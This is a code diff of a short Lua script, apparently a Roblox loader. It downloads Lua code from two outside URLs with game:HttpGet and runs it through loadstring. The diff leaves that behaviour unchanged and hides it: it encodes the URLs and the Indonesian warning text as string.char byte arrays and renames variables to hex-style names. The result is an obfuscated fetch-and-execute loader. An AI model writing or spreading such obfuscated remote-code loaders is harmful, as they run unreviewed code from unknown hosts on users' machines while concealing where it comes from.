@@ -1,16 +1,11 @@
-local scripts = {
-    "https://project-reverse.org/api/run/3a4bd4cb092f4bc3a2dce52291159c6f",
-    "https://api.jnkie.com/api/v1/luascripts/public/2fc096ab88d2ab959fce239713bd3e165f03410b4a089f80928238e112258cd4/download"
-}
-
-for _, url in ipairs(scripts) do
-    task.spawn(function()
-        local success, err = pcall(function()
-            loadstring(game:HttpGet(url))()
-        end)
-        if not success then
-            warn("Gagal memuat script (" .. url .. "): " .. tostring(err))
-        end
-    end)
+local _0x6E3D = {string.char(104,116,116,112,115,58,47,47,112,114,111,106,101,99,116,45,114,101,118,101,114,115,101,46,111,114,103,47,97,112,105,47,114,117,110,47,51,97,52,98,100,52,99,98,48,57,50,102,52,98,99,51,97,50,100,99,101,53,50,50,57,49,49,53,57,99,54,102),string.char(104,116,116,112,115,58,47,47,97,112,105,46,106,110,107,105,101,46,99,111,109,47,97,112,105,47,118,49,47,108,117,97,115,99,114,105,112,116,115,47,112,117,98,108,105,99,47,50,102,99,48,57,54,97,98,56,56,100,50,97,98,57,53,57,102,99,101,50,51,57,55,49,51,98,100,51,101,49,54,53,102,48,51,52,49,48,98,52,97,48,56,57,102,56,48,57,50,56,50,51,56,101,49,49,50,50,53,56,99,100,52,47,100,111,119,110,108,111,97,100)}
+for _, url in ipairs(_0x6E3D) do
+task.spawn(function()
+local _0xA853, _0x1EBC = pcall(function()
+loadstring(game:HttpGet(url))()
+end)
+if not _0xA853 then
+warn(string.char(71,97,103,97,108,32,109,101,109,117,97,116,32,115,99,114,105,112,116,32,40).. url ..string.char(41,58,32).. tostring(_0x1EBC))
 end
-
+end)
+end
